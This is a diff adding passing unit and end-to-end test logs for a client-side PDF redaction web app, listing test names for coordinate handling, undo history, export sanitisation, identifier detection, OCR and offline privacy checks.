+ ✓ tests/unit/coords.test.ts > building and clamping rects > clips boxes that extend off the page 0ms
+ ✓ tests/unit/coords.test.ts > screen pointer -> page fraction > is independent of zoom and scroll because it uses the element box 0ms
+ ✓ tests/unit/coords.test.ts > PDF points -> stored rect > flips the y axis (PDF origin is bottom-left) 0ms
+ ✓ tests/unit/coords.test.ts > PDF points -> stored rect > handles a visible area that does not start at 0,0 0ms
+ ✓ tests/unit/coords.test.ts > stored rect -> export canvas pixels > unrotated page at 2x 0ms
+ ✓ tests/unit/coords.test.ts > stored rect -> export canvas pixels > 90 degree page: canvas is landscape and the box turns with it 0ms
+ ✓ tests/unit/coords.test.ts > stored rect -> export canvas pixels > the same stored box gives proportional pixels at any export scale 0ms
+ ✓ tests/unit/coords.test.ts > adjustRect (move and resize) > moves without changing size and stays on the page 1ms
+ ✓ tests/unit/coords.test.ts > adjustRect (move and resize) > resizes from a corner and never turns inside out 0ms
+ ✓ tests/unit/coords.test.ts > adjustRect (move and resize) > clamps resizing to the page edge 0ms
+ ✓ tests/unit/redactionReducer.test.ts > redaction history > adds boxes and undoes them one by one 3ms
+ ✓ tests/unit/redactionReducer.test.ts > redaction history > redo restores exactly what was undone 1ms
+ ✓ tests/unit/redactionReducer.test.ts > redaction history > a new action after undo discards the redo branch 0ms
+ ✓ tests/unit/redactionReducer.test.ts > redaction history > undo and redo do nothing at the ends 0ms
+ ✓ tests/unit/redactionReducer.test.ts > redaction history > caps history length 5ms
+ ✓ tests/unit/redactionReducer.test.ts > deleting and clearing > deletes one box and clears its selection 0ms
+ ✓ tests/unit/redactionReducer.test.ts > deleting and clearing > clear page removes only that page, and is undoable 0ms
+ ✓ tests/unit/redactionReducer.test.ts > deleting and clearing > clear all is a single undoable step 0ms
+ ✓ tests/unit/redactionReducer.test.ts > deleting and clearing > no-op actions do not pollute history 1ms
+ ✓ tests/unit/redactionReducer.test.ts > deleting and clearing > selection is not part of undo history 0ms
+ ✓ tests/unit/redactionReducer.test.ts > page edits and moving boxes > turns a page both ways and wraps around 0ms
+ ✓ tests/unit/redactionReducer.test.ts > page edits and moving boxes > removes and restores a page, with undo in the same history as boxes 0ms
+ ✓ tests/unit/redactionReducer.test.ts > page edits and moving boxes > moves a box as one undo step and keeps it selected 0ms
+ ✓ tests/unit/redactionReducer.test.ts > page edits and moving boxes > effective rotation adds the user turn to the page own rotation 0ms
+ ✓ tests/unit/leaveGuard.test.ts > leave warning stays quiet only while a mail app opens > is quiet for one second after a mailto click, then warns again 3ms
+ ✓ tests/unit/export.test.ts > snapping boxes to whole pixels > rounds outward and adds a 1px margin, so partly covered pixels become black 2ms
+ ✓ tests/unit/export.test.ts > snapping boxes to whole pixels > never goes outside the canvas 0ms
+ ✓ tests/unit/export.test.ts > export resolution > uses the requested DPI for normal pages 0ms
+ ✓ tests/unit/export.test.ts > export resolution > reduces resolution for huge pages to stay under the device canvas limit 0ms
+ ✓ tests/unit/export.test.ts > structure scan ignores binary image data > removes stream contents 1ms
+ ✓ tests/unit/export.test.ts > output file name > never reuses the original name, which may hold a person's name or an ID 0ms
+ ✓ tests/unit/export.test.ts > output file name > flags typed names that carry an identifier, with _ or - between words 9ms
+ ✓ tests/unit/export.test.ts > output file name > makes typed names safe for any system 1ms
+ ✓ tests/unit/export.test.ts > whole-document memory ceiling > scales with the memory the browser reports, within limits 1ms
+ ✓ tests/unit/export.test.ts > whole-document memory ceiling > is cautious when the browser does not say, more so on phones 0ms
+ ✓ tests/unit/export.test.ts > structure scan edge cases > finds structure after a stream whose end marker has no line break before it 0ms
+ ✓ tests/unit/export.test.ts > structure scan edge cases > decodes escaped names, so /J#53 is seen as /JS 0ms
+ ✓ tests/unit/validate.test.ts > PDF signature check > accepts a header at the start 1ms
+ ✓ tests/unit/validate.test.ts > PDF signature check > accepts a header after a few junk bytes (real-world generators) 0ms
+ ✓ tests/unit/validate.test.ts > PDF signature check > rejects a header beyond the first 1024 bytes 0ms
+ ✓ tests/unit/validate.test.ts > PDF signature check > rejects other formats 0ms
+ ✓ tests/unit/validate.test.ts > validation errors > empty file 0ms
+ ✓ tests/unit/validate.test.ts > validation errors > too large 0ms
+ ✓ tests/unit/validate.test.ts > validation errors > not a PDF 0ms
+ ✓ tests/unit/validate.test.ts > validation errors > valid 0ms
+ ✓ tests/unit/validate.test.ts > validation errors > rejects oversize files before reading them 5ms
+ ✓ tests/unit/barcodes.test.ts > cornersToRect > pads the code on every side and converts to fractions 2ms
+ ✓ tests/unit/barcodes.test.ts > cornersToRect > covers a tilted code by its bounding box 0ms
+ ✓ tests/unit/barcodes.test.ts > cornersToRect > maps a code on a 90 degree page back to stored coordinates 0ms
+ ✓ tests/unit/barcodes.test.ts > cornersToRect > never goes outside the page 1ms
+ ✓ tests/unit/barcodes.test.ts > labels > names QR codes, other 2D codes and linear barcodes 0ms
+ ✓ tests/unit/barcodes.test.ts > labels > shortens long content for the preview 1ms
+ ✓ tests/unit/barcodes.test.ts > imageCandidates > suggests photos on text pages 2ms
+ ✓ tests/unit/barcodes.test.ts > imageCandidates > skips full-page backgrounds and scanned pages 0ms
+ ✓ tests/unit/barcodes.test.ts > imageCandidates > skips an image that is a QR code already suggested 1ms
+ ✓ tests/unit/viewport.test.ts > displayed page size > keeps portrait for 0 and 180 degrees 2ms
+ ✓ tests/unit/viewport.test.ts > displayed page size > swaps width and height for 90 and 270 degrees 0ms
+ ✓ tests/unit/viewport.test.ts > fit to width > fills the available width 0ms
+ ✓ tests/unit/viewport.test.ts > fit to width > uses the rotated width for sideways pages 0ms
+ ✓ tests/unit/viewport.test.ts > fit to width > never returns zero or NaN for a hidden container 0ms
+ ✓ tests/unit/viewport.test.ts > canvas pixel ratio (memory guard) > uses the device pixel ratio when the canvas is small enough 0ms
+ ✓ tests/unit/viewport.test.ts > canvas pixel ratio (memory guard) > reduces density so the canvas stays under the pixel budget 0ms
+ ✓ tests/unit/viewport.test.ts > canvas pixel ratio (memory guard) > treats missing devicePixelRatio as 1 0ms
+ ✓ tests/unit/newId.test.ts > newId > makes a v4 UUID even where randomUUID is missing (http pages) 5ms
+ ✓ tests/unit/viewerReducer.test.ts > viewer reducer > starts on the first page at fit width 2ms
+ ✓ tests/unit/viewerReducer.test.ts > viewer reducer > does not go before the first or after the last page 1ms
+ ✓ tests/unit/viewerReducer.test.ts > viewer reducer > steps zoom through fixed levels and clamps at the ends 0ms
+ ✓ tests/unit/viewerReducer.test.ts > viewer reducer > a new document resets page and zoom 0ms
+ ✓ tests/unit/validators.test.ts > Luhn (card numbers) > accepts well-known test card numbers 4ms
+ ✓ tests/unit/validators.test.ts > Luhn (card numbers) > rejects a single changed digit 0ms
+ ✓ tests/unit/validators.test.ts > Luhn (card numbers) > rejects short numbers 0ms
+ ✓ tests/unit/validators.test.ts > Verhoeff (Aadhaar) > validates check digits 0ms
+ ✓ tests/unit/validators.test.ts > Verhoeff (Aadhaar) > catches swapped adjacent digits (what Verhoeff is designed for) 0ms
+ ✓ tests/unit/validators.test.ts > Verhoeff (Aadhaar) > rejects numbers starting with 0 or 1, wrong lengths, and placeholders 0ms
+ ✓ tests/unit/barcodeScan.test.ts > QR and barcode scan over all pages > is done only when every page was checked 2ms
+ ✓ tests/unit/barcodeScan.test.ts > QR and barcode scan over all pages > is partial, naming the pages, when some pages fail 0ms
+ ✓ tests/unit/barcodeScan.test.ts > QR and barcode scan over all pages > is an error when no page could be checked, even if nothing was found 0ms
+ ✓ tests/unit/barcodeScan.test.ts > QR and barcode scan over all pages > returns nothing once cancelled 0ms
+ ✓ tests/unit/dedupe.test.ts > withoutDuplicates > drops a finding sitting on an existing one, keeps new ones 2ms
+ ✓ tests/unit/dedupe.test.ts > withoutDuplicates > drops repeats within the new batch too 0ms
+
+ Test Files  20 passed (20)
+      Tests  218 passed (218)
+   Start at  19:57:59
+   Duration  1.97s (tests 56%, import 35%, transform 7%, worker 2%)
+
+    Isolate  20 workers spawned · ~101ms startup each (spawn + environment, per file)
+             at least ~570ms faster with isolate: false — reuses workers across files instead of one per file
+```
+
+## `test-output/e2e.txt`
+
+```
+
+Running 88 tests using 2 workers
+
+  ✓   2 [desktop] › tests/e2e/barcodes.spec.ts:81:1 › the original fixture really has readable codes (so the test above means something) (414ms)
+  ✓   3 [desktop] › tests/e2e/detection.spec.ts:5:1 › finds fake identifiers and shows them for review, without redacting anything yet (1.3s)
+  ✓   1 [desktop] › tests/e2e/barcodes.spec.ts:26:1 › finds QR codes, barcodes and photos, and the export leaves no readable code (3.0s)
+  ✓   4 [desktop] › tests/e2e/detection.spec.ts:21:1 › accept one, reject one, restore it, and undo an accept (1.6s)
+  ✓   5 [desktop] › tests/e2e/detection.spec.ts:44:1 › redact all creates boxes for every pending suggestion in one undo step (1.2s)
+  ✓   6 [desktop] › tests/e2e/detection.spec.ts:55:1 › deleting a box made from a suggestion returns it to the review list (1.5s)
+  ✓   7 [desktop] › tests/e2e/detection.spec.ts:64:1 › accepted box lands on the identifier as rendered by PDF.js (1.2s)
+  ✓   8 [desktop] › tests/e2e/detection.spec.ts:93:1 › scanned PDF: clear message and no false comfort (1.2s)
+  ✓   9 [desktop] › tests/e2e/detection.spec.ts:101:1 › text PDF with nothing found: says so, and asks the user to check (1.8s)
+  ✓  10 [desktop] › tests/e2e/detection.spec.ts:107:1 › split and wrapped identifiers are found (1.3s)
+  ✓  11 [desktop] › tests/e2e/detection.spec.ts:115:1 › tapping a dashed suggestion on the page redacts it (1.2s)
+  ✓  12 [desktop] › tests/e2e/editing.spec.ts:29:1 › turning a page changes its shape, keeps boxes on the content, and undo turns it back (1.6s)
+  ✓  13 [desktop] › tests/e2e/editing.spec.ts:52:1 › a turned page exports turned (1.4s)
+  ✓  15 [desktop] › tests/e2e/editing.spec.ts:91:1 › black out page covers the whole page in the export (1.9s)
+  ✓  14 [desktop] › tests/e2e/editing.spec.ts:64:1 › removed pages are left out of the export, and the last page cannot be removed (3.2s)
+  ✓  16 [desktop] › tests/e2e/editing.spec.ts:105:1 › a selected box can be moved, resized and nudged with the keyboard, each as one undo step (2.0s)
+  ✓  17 [desktop] › tests/e2e/editing.spec.ts:149:1 › thumbnails jump to a page and show removed pages (1.5s)
+  ✓  18 [desktop] › tests/e2e/export.spec.ts:31:1 › fake payslip: redacted values are gone from every layer of the file (1.7s)
+  ✓  19 [desktop] › tests/e2e/export.spec.ts:86:1 › metadata, XMP and attachments are not carried over (1.7s)
+  ✓  20 [desktop] › tests/e2e/export.spec.ts:104:1 › annotations, hidden notes and JavaScript are removed (1.4s)
+  ✓  21 [desktop] › tests/e2e/export.spec.ts:117:1 › form fields: values are visible in the editor, redactable, and flattened to pixels (1.5s)
+  ✓  23 [desktop] › tests/e2e/export.spec.ts:159:1 › rotated page: the red marker lands in the same displayed spot in the output (2.3s)
+  ✓  22 [desktop] › tests/e2e/export.spec.ts:138:1 › page count, sizes and orientation are preserved (rotated and mixed sizes) (3.4s)
+  ✓  24 [desktop] › tests/e2e/export.spec.ts:181:1 › a box drawn on a rotated page is burned at the right place (2.0s)
+  ✓  25 [desktop] › tests/e2e/export.spec.ts:207:1 › high resolution produces a larger, sharper file (1.9s)
+  ✓  26 [desktop] › tests/e2e/export.spec.ts:221:1 › export can be cancelled, and no file is offered (1.7s)
+  ✓  28 [desktop] › tests/e2e/export.spec.ts:242:1 › export makes no network requests beyond our own static files (1.6s)
+  ✓  29 [desktop] › tests/e2e/ocr.spec.ts:7:1 › mixed page: reads the image by itself and finds the PAN, name and DOB inside it (2.0s)
+  ✓  30 [desktop] › tests/e2e/ocr.spec.ts:31:1 › scanned payslip: OCR runs by itself and finds identifiers on a page with no text layer (3.0s)
+  ✓  31 [desktop] › tests/e2e/ocr.spec.ts:44:1 › photocopied ID card with bilingual labels: OCR finds the PAN, name and date of birth (3.1s)
+  ✓  32 [desktop] › tests/e2e/ocr.spec.ts:55:1 › "Missed something?" scans deeper without listing anything twice and keeps decisions (3.2s)
+  ✓  33 [desktop] › tests/e2e/polish.spec.ts:5:1 › privacy page opens from the footer link and closes with Escape (424ms)
+  ✓  27 [desktop] › tests/e2e/export.spec.ts:233:1 › 100-page export completes and keeps every page (14.5s)
+  ✓  34 [desktop] › tests/e2e/polish.spec.ts:14:1 › keyboard only: add a box, move and resize it with arrow keys (1.4s)
+  ✓  35 [desktop] › tests/e2e/polish.spec.ts:27:1 › "What did we miss?" opens an email that contains nothing from the document (1.2s)
+  ✓  37 [desktop] › tests/e2e/polish.spec.ts:70:1 › closing with unsaved boxes asks first, and the logo does too (1.6s)
+  ✓  36 [desktop] › tests/e2e/polish.spec.ts:37:1 › remember my boxes: off by default; when on, the same file offers to restore; forget clears it (3.6s)
+  ✓  38 [desktop] › tests/e2e/polish.spec.ts:94:1 › next finding jumps to it and highlights it (2.0s)
+  ✓  39 [desktop] › tests/e2e/polish.spec.ts:107:1 › with no work yet, the logo goes straight to the home page (1.2s)
+  ✓  40 [desktop] › tests/e2e/privacy.spec.ts:11:1 › viewing a PDF with sensitive data makes no third-party or upload requests (1.3s)
+  ✓  41 [desktop] › tests/e2e/privacy.spec.ts:34:1 › the Content Security Policy blocks connections to other servers (199ms)
+  ✓  43 [desktop] › tests/e2e/privacy.spec.ts:64:1 › nothing about the document is stored in the browser (1.2s)
+  ✓  42 [desktop] › tests/e2e/privacy.spec.ts:47:1 › the app keeps working offline once loaded (1.6s)
+  ✓  44 [desktop] › tests/e2e/privacy.spec.ts:76:1 › works offline even if the connection drops before the first file is opened (2.3s)
+  ✓  45 [desktop] › tests/e2e/privacy.spec.ts:92:1 › on a computer, reading scans works even if the connection drops before the first file (3.0s)
+  ✓  47 [desktop] › tests/e2e/privacy.spec.ts:142:1 › React sets style values in a way the security policy allows (the export bar really moves) (213ms)
+  ✓  46 [desktop] › tests/e2e/privacy.spec.ts:106:1 › a whole journey sends nothing anywhere, and breaks no security rule (1.7s)
+  ✓  48 [desktop] › tests/e2e/redaction.spec.ts:21:1 › drawing a box with the mouse stores page fractions (1.6s)
+  ✓  49 [desktop] › tests/e2e/redaction.spec.ts:27:1 › dragging up and to the left also works (1.5s)
+  ✓  50 [desktop] › tests/e2e/redaction.spec.ts:32:1 › a tiny accidental drag does not create a box (1.5s)
+  ✓  51 [desktop] › tests/e2e/redaction.spec.ts:37:1 › boxes stay on the same spot of the page at every zoom level (2.1s)
+  ✓  52 [desktop] › tests/e2e/redaction.spec.ts:48:1 › boxes stay aligned when the window is resized (1.6s)
+  ✓  53 [desktop] › tests/e2e/redaction.spec.ts:57:1 › undo, redo, clear page and clear all (2.4s)
+  ✓  54 [desktop] › tests/e2e/redaction.spec.ts:93:1 › select a box and delete it with the button or the keyboard (1.8s)
+  ✓  55 [desktop] › tests/e2e/redaction.spec.ts:105:1 › with drawing off, dragging does not create boxes (1.6s)
+  ✓  56 [desktop] › tests/e2e/review-fixes.spec.ts:9:1 › export says what the new file loses and lets you rename it (1.6s)
+  ✓  57 [desktop] › tests/e2e/review-fixes.spec.ts:29:1 › dialogs keep keyboard focus inside, close on Escape and hand focus back (1.4s)
+  ✓  58 [desktop] › tests/e2e/review-fixes.spec.ts:44:1 › the Review count says what it counts (1.7s)
+  ✓  59 [desktop] › tests/e2e/rotation.spec.ts:28:3 › page 1: our rotation maths matches PDF.js rendering (1.3s)
+  ✓  60 [desktop] › tests/e2e/rotation.spec.ts:28:3 › page 2: our rotation maths matches PDF.js rendering (1.4s)
+  ✓  61 [desktop] › tests/e2e/rotation.spec.ts:28:3 › page 3: our rotation maths matches PDF.js rendering (1.6s)
+  ✓  62 [desktop] › tests/e2e/rotation.spec.ts:28:3 › page 4: our rotation maths matches PDF.js rendering (1.5s)
+  ✓  63 [desktop] › tests/e2e/rotation.spec.ts:43:1 › a box drawn on a 90 degree page is stored in unrotated coordinates (1.7s)
+  ✓  64 [desktop] › tests/e2e/rotation.spec.ts:56:1 › a box over the red bar on every rotated page covers red pixels (2.3s)
+  ✓  65 [desktop] › tests/e2e/security.spec.ts:11:1 › hidden text (white, under a box, invisible, off-page, tiny, orphaned, in metadata) never reaches the export (1.7s)
+  ✓  66 [desktop] › tests/e2e/security.spec.ts:35:1 › a file name that contains an identifier is not reused for the download (1.4s)
+  ✓  67 [desktop] › tests/e2e/security.spec.ts:49:1 › a hostile file name is shown as plain text, never run as code (1.1s)
+  ✓  69 [desktop] › tests/e2e/share.spec.ts:63:1 › Send it belongs to the finished screen only (1.5s)
+  ✓  68 [desktop] › tests/e2e/share.spec.ts:27:1 › WhatsApp and Gmail save the redacted file, open the app and say where to attach it (2.9s)
+  ✓  70 [desktop] › tests/e2e/viewer.spec.ts:5:1 › opens a multi-page PDF and navigates between pages (1.3s)
+  ✓  71 [desktop] › tests/e2e/viewer.spec.ts:20:1 › the rendered canvas actually contains the page drawing (1.1s)
+  ✓  72 [desktop] › tests/e2e/viewer.spec.ts:32:1 › respects page rotation (1.3s)
+  ✓  73 [desktop] › tests/e2e/viewer.spec.ts:43:1 › zoom changes page size proportionally and fit resets it (1.4s)
+  ✓  74 [desktop] › tests/e2e/viewer.spec.ts:56:1 › pages resize with the window (1.1s)
+  ✓  76 [desktop] › tests/e2e/viewer.spec.ts:80:5 › errors are clear › 14-not-a-pdf.pdf (448ms)
+  ✓  77 [desktop] › tests/e2e/viewer.spec.ts:80:5 › errors are clear › 15-corrupt.pdf (525ms)
+  ✓  78 [desktop] › tests/e2e/viewer.spec.ts:80:5 › errors are clear › 16-empty.pdf (273ms)
+  ✓  75 [desktop] › tests/e2e/viewer.spec.ts:64:1 › mixed page sizes all render (1.7s)
+  ✓  79 [desktop] › tests/e2e/viewer.spec.ts:80:5 › errors are clear › 13-too-many-pages-101.pdf (618ms)
+  ✓  81 [desktop] › tests/e2e/viewer.spec.ts:98:1 › closing returns to the start screen (1.3s)
+  ✓  80 [desktop] › tests/e2e/viewer.spec.ts:87:1 › password-protected PDF: wrong then right password (1.9s)
+  ✓  83 [mobile] › tests/e2e/mobile.spec.ts:14:1 › no horizontal scrolling on the start screen (286ms)
+  ✓  82 [mobile] › tests/e2e/mobile.spec.ts:4:1 › on a phone, pages fit the screen width and navigation works (1.5s)
+  ✓  84 [mobile] › tests/e2e/mobile.spec.ts:20:1 › drawing a box with a finger (real touch events) (1.5s)
+  ✓  86 [mobile] › tests/e2e/mobile.spec.ts:65:1 › findings open as a bottom sheet on phones (1.2s)
+  ✓  85 [mobile] › tests/e2e/mobile.spec.ts:48:1 › in scroll mode a finger drag scrolls instead of drawing (1.7s)
+  ✓  87 [mobile] › tests/e2e/mobile.spec.ts:76:1 › on a phone, Share hands the redacted PDF to the phone share menu (1.8s)
+  ✓  88 [mobile] › tests/e2e/mobile.spec.ts:103:1 › on a phone, a first scan opened offline says why it can’t be read, and boxing still works (2.3s)
+
+  88 passed (1.4m)
+```
